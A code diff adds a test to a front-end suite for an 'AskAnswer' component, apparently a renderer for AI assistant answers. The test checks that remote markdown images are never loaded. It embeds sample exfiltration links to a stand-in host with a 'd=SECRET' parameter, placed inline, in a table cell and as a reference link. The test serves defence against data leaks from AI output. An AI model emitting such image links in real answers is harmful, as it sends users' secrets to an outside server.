@@ -135,3 +135,24 @@ describe("AskAnswer", () => {
     ).toBeTruthy();
   });
 });
+
+describe("AskAnswer images", () => {
+  it("never loads a remote image, inline or by reference, in an answer", () => {
+    const { container } = show(
+      [
+        "Summary ![chart](https://evil.example/a.png?d=SECRET)",
+        "",
+        "| Task | Note |",
+        "| --- | --- |",
+        "| T | ![cell](https://evil.example/b.png?d=SECRET) |",
+        "",
+        "Also ![ref][1]",
+        "",
+        "[1]: https://evil.example/c.png?d=SECRET",
+      ].join("\n"),
+    );
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("evil.example");
+    expect(screen.getByText("chart")).toBeTruthy();
+  });
+});
